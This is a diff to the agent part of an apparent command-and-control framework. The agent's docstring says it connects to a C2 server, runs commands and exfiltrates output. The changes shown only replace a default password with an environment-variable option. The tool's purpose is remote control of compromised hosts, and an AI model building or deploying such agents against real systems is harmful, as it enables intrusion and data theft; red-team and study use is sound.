@@ -9,11 +9,10 @@ The author assumes NO LIABILITY for misuse.
 Agent component: Connects to C2 server, executes commands, exfiltrates output via AES.
 """
 
-import json
 import logging
+import os
 import socket
 import subprocess
-import sys
 import time
 from typing import Optional
 
@@ -56,20 +55,27 @@ class C2Agent:
     returns encrypted output.
 
     Usage:
-        agent = C2Agent(server_host="192.168.1.100", server_port=4443, password="changeme")
+        agent = C2Agent(server_host="192.168.1.100", server_port=4443, password="your-secret")
         agent.run()
+
+    Password can also be provided via the C2_PASSWORD environment variable.
     """
 
     def __init__(
         self,
         server_host: str = "127.0.0.1",
         server_port: int = 4443,
-        password: str = "changeme",
+        password: Optional[str] = None,
         reconnect_delay: float = 10.0,
         max_retries: int = 0,  # 0 = infinite
     ):
         self.server_host = server_host
         self.server_port = server_port
+        if password is None:
+            password = os.environ.get("C2_PASSWORD")
+            if password is None:
+                raise ValueError("Password must be provided via argument or C2_PASSWORD env var")
+            log.warning("Using password from C2_PASSWORD environment variable — this is insecure")
         self.password = password
         self.fernet = derive_key(password)
         self.reconnect_delay = reconnect_delay
@@ -228,7 +234,7 @@ def main() -> None:
     parser = argparse.ArgumentParser(description="C2-Framework-Lite Agent")
     parser.add_argument("--host", default="127.0.0.1", help="C2 server host")
     parser.add_argument("--port", type=int, default=4443, help="C2 server port")
-    parser.add_argument("--password", default="changeme", help="Encryption password")
+    parser.add_argument("--password", help="Encryption password (or set C2_PASSWORD env var)")
     parser.add_argument("--retries", type=int, default=0, help="Max reconnect retries (0=infinite)")
     args = parser.parse_args()
 
